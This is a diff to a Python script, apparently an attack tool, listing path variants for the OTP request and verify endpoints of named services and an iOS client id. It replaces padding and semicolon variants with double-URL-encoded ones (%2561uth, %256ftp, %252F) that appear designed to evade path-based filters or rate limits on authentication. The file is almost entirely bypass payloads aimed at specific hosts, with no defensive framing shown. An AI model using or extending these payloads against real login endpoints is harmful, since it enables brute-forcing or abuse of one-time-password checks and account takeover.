@@ -15,14 +15,13 @@ def _pad(n):
     return "A" * n
 CANDS = [
     (BASE, "/api/v2/auth;x=1/otp/request", "/api/v2/auth;x=1/otp/verify", "semi_auth", "io.bb2.client", "ios"),
-    (BASE, "/api/v2/auth;d=" + _pad(1000) + "/otp/request", "/api/v2/auth;d=" + _pad(1000) + "/otp/verify", "pad_1k", "io.bb2.client", "ios"),
-    (BASE, "/api/v2/auth;d=" + _pad(3000) + "/otp/request", "/api/v2/auth;d=" + _pad(3000) + "/otp/verify", "pad_3k", "io.bb2.client", "ios"),
-    (BASE, "/api/v2/auth;d=" + _pad(8000) + "/otp/request", "/api/v2/auth;d=" + _pad(8000) + "/otp/verify", "pad_8k", "io.bb2.client", "ios"),
-    (BASE, "/api/v2/auth;d=" + _pad(12000) + "/otp/request", "/api/v2/auth;d=" + _pad(12000) + "/otp/verify", "pad_12k", "io.bb2.client", "ios"),
+    (BASE, "/api/v2/auth/%2561uth/otp/request", "/api/v2/auth/%2561uth/otp/verify", "dbl_auth_a", "io.bb2.client", "ios"),
+    (BASE, "/api/v2/%2561uth/otp/request", "/api/v2/%2561uth/otp/verify", "dbl_v2_auth_a", "io.bb2.client", "ios"),
+    (BASE, "/api/v2/auth/%256ftp/request", "/api/v2/auth/%256ftp/verify", "dbl_otp_o", "io.bb2.client", "ios"),
+    (BASE, "/api/v2/auth/otp/%2572equest", "/api/v2/auth/otp/%2572equest", "dbl_req_r", "io.bb2.client", "ios"),
+    (BASE, "/api/v2/auth%252Fotp/request", "/api/v2/auth%252Fotp/verify", "dbl_slash", "io.bb2.client", "ios"),
+    (BASE, "/api/v2/auth/%256f%2574%2570/request", "/api/v2/auth/%256f%2574%2570/verify", "dbl_otp_all", "io.bb2.client", "ios"),
     ("https://apiss.ardkon.com", "/api/v2/auth;x=1/otp/request", "/api/v2/auth;x=1/otp/verify", "host_apiss_semi_auth", "io.bb2.client", "ios"),
-    ("https://api-v2.2bb2.io", "/api/v2/auth;x=1/otp/request", "/api/v2/auth;x=1/otp/verify", "host_apiv2_semi_auth", "io.bb2.client", "ios"),
-    (BASE, "/api/v2/auth;x=1/otp/request", "/api/v2/auth;x=1/otp/verify", "app_client1_semi_auth", "client1.bb2.io", "ios"),
-    (BASE, "/api/v2/auth;x=1/otp;y=1/request", "/api/v2/auth;x=1/otp;y=1/verify", "semi_both", "io.bb2.client", "ios"),
     (BASE, "/api/v2/auth/otp;x=1/request", "/api/v2/auth/otp;x=1/verify", "semi_x1", "io.bb2.client", "ios"),
 ]
 
